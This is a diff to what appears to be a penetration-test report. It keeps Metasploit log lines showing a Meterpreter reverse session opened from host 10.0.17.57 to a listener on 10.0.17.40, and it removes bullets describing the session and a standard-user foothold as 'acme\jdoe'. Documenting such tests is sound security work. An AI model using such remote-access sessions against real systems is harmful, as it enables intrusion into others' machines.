@@ -54,10 +54,6 @@ Upon execution, the following session was established:
 `[!] https://10.0.17.40:14000 handling request from 10.0.17.57; (UUID: 543o7fte) Without a database connected that payload UUID tracking will not work!
 `[*] Meterpreter session 2 opened (10.0.17.40:14000 -> 10.0.17.57:53088)`
 
-*   **ID:** Unique identifier for the session.
-*   **Type:** `meterpreter` indicates full-featured agent connection.
-*   **User:** `acme\jdoe` confirms initial foothold as standard user.
-
 ### Phase 2: Enumeration
 **Modules Executed:**
 
